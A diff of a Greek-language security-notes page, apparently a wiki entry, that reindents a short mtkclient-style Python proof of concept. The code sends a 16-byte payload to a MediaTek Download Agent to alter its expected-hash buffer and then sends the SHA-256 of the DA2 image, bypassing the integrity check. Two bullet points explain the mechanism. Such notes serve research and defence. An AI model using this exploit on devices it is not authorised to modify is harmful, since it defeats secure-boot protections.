@@ -23,13 +23,13 @@
 ## Μοτίβο Minimal PoC (τύπου mtkclient)
 ```python
 if self.xsend(self.Cmd.BOOT_TO):
-payload = bytes.fromhex("a4de2200000000002000000000000000")
-if self.xsend(payload) and self.status() == 0:
-import hashlib
-da_hash = hashlib.sha256(self.daconfig.da2).digest()
-if self.xsend(da_hash):
-self.status()
-self.info("All good!")
+    payload = bytes.fromhex("a4de2200000000002000000000000000")
+    if self.xsend(payload) and self.status() == 0:
+        import hashlib
+        da_hash = hashlib.sha256(self.daconfig.da2).digest()
+        if self.xsend(da_hash):
+            self.status()
+            self.info("All good!")
 ```
 - Το 16-byte `payload` αναπαράγει το blob που παρατηρήθηκε στο paid-tool workflow και χρησιμοποιήθηκε από τη δημοσιευμένη υλοποίηση για την τροποποίηση του buffer του αναμενόμενου hash. Είναι loader-specific και όχι portable patch για hash slot σε κάθε SoC ή DA.<sup>[[1]](#references)[[2]](#references)</sup>
 - Το `sha256(...).digest()` στέλνει raw bytes (όχι hex), ώστε το DA1 να συγκρίνει με τον τροποποιημένο buffer.
